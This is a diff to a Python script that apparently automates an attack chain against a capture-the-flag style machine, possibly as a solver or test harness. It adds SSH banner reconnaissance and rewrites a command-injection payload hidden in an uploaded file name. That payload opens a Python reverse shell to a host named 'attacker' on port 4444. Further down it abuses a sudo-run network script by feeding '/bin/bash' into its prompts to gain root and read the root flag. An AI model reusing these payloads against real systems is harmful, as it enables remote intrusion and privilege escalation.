@@ -10,6 +10,7 @@ import shlex
 import socket
 import tarfile
 import time
+from urllib.parse import urlparse
 
 import requests
 
@@ -59,6 +60,13 @@ def expect_text(sock, marker, timeout=12):
     joined = b"".join(chunks).decode("utf-8", errors="replace")
     raise AssertionError(f"Timed out waiting for {marker!r}; received: {joined[-3000:]}")
 
+
+target_host = urlparse(BASE).hostname
+ssh_socket = socket.create_connection((target_host, 22), timeout=8)
+ssh_banner = ssh_socket.recv(128)
+ssh_socket.close()
+require(b"OpenSSH_7.4" in ssh_banner, f"Unexpected SSH banner: {ssh_banner!r}")
+print("PASS: external reconnaissance confirmed SSH and HTTP services")
 
 session = requests.Session()
 
@@ -113,10 +121,10 @@ listener.listen(1)
 listener.settimeout(195)
 
 callback = (
-    "127_0_0_1$(python -c 'import socket,os;"
+    "x;python -c 'import socket,os;"
     "s=socket.create_connection((\"attacker\",4444));"
     "[os.dup2(s.fileno(),fd) for fd in (0,1,2)];"
-    "os.execvp(\"bash\",[\"bash\",\"-i\"])').txt"
+    "os.execvp(\"bash\",[\"bash\",\"-i\"])' ;#"
 )
 create_command = "touch " + shlex.quote("/var/www/html/uploads/" + callback)
 run_as_apache(create_command)
@@ -147,13 +155,13 @@ with conn:
 
     send_line(conn, "sudo -n /usr/local/sbin/changename.sh")
     expect_text(conn, "interface NAME:", timeout=12)
-    send_line(conn, "networked /bin/bash")
+    send_line(conn, "0xdf")
     expect_text(conn, "interface PROXY_METHOD:", timeout=8)
-    send_line(conn, "networked")
+    send_line(conn, "a /bin/bash")
     expect_text(conn, "interface BROWSER_ONLY:", timeout=8)
-    send_line(conn, "no")
+    send_line(conn, "b")
     expect_text(conn, "interface BOOTPROTO:", timeout=8)
-    send_line(conn, "none")
+    send_line(conn, "c")
     time.sleep(2)
 
     send_line(conn, "id -u; cat /root/root.txt; exit")
